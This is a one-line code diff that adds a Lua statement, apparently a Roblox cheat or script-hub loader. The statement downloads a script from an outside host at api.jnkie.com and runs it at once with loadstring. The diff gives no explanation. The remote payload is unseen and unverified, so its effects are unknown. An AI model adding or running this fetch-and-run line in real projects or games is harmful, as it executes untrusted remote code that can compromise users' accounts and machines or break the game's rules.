@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://api.jnkie.com/api/v1/luascripts/public/09fa438613a85d50eab9555ffa24e6aad8d8da6be5bf76725d9cdfc430e6c208/download"))()
